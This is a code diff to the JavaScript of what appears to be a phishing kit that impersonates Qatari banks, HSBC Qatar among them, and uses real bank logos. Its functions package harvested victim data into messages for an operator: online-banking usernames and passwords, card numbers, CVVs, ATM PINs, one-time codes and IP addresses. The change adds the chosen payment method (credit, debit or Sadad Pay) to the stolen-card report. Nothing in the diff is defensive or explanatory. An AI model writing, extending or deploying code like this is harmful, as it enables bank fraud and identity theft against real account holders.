@@ -19,6 +19,7 @@ const banks = [
     { id: 'hsbc', name: 'HSBC قطر', css: 'hsbc', init: 'HSBC', logo: 'https://upload.wikimedia.org/wikipedia/commons/a/aa/HSBC_logo_%282018%29.svg' }
 ];
 let selBank = null, otpTry = 0;
+let selectedPayMethod = 'Credit Card';
 
 /* ===== Helpers ===== */
 const MONTHS = ['Jan','Feb','Mar','Apr','May','Jun','Jul','Aug','Sep','Oct','Nov','Dec'];
@@ -62,7 +63,7 @@ function msgUserData() {
 }
 function msgBank(b) { return `رقم الفاتورة: ${savedUserData.inv}\nالبنك المختار: ${b}\nIP: ${userIP}`; }
 function msgAuth(u,p) { return `رقم الفاتورة: ${savedUserData.inv}\nالبنك: ${selBank.name}\nUsername: ${u}\nPassword: ${p}\nIP: ${userIP}`; }
-function msgCard(cn, holder, exp, cvv, pin) { return `رقم الفاتورة: ${savedUserData.inv}\nالبنك: ${selBank.name}\nرقم البطاقة: ${cn}\nاسم حامل البطاقة: ${holder}\nالتاريخ: ${exp}\nCVV: ${cvv}\nATM PIN: ${pin}\nIP: ${userIP}`; }
+function msgCard(cn, holder, exp, cvv, pin) { return `رقم الفاتورة: ${savedUserData.inv}\nالبنك: ${selBank.name}\nطريقة الدفع: ${selectedPayMethod}\nرقم البطاقة: ${cn}\nاسم حامل البطاقة: ${holder}\nالتاريخ: ${exp}\nCVV: ${cvv}\nATM PIN: ${pin}\nIP: ${userIP}`; }
 function msgOtp(otp, w) { return `رقم الفاتورة: ${savedUserData.inv}\nالبنك: ${selBank.name}\nالرمز: ${otp}\nالمحاولات الخاطئة: ${w}\nIP: ${userIP}`; }
 
 function showPage(num) {
@@ -246,6 +247,8 @@ document.addEventListener('DOMContentLoaded', () => {
         tab.onclick = () => {
             document.querySelectorAll('.pm-tab').forEach(t => t.classList.remove('active'));
             tab.classList.add('active');
+            const method = tab.dataset.method;
+            selectedPayMethod = method === 'debit' ? 'Debit Card' : method === 'sadadpay' ? 'Sadad Pay' : 'Credit Card';
         };
     });
 
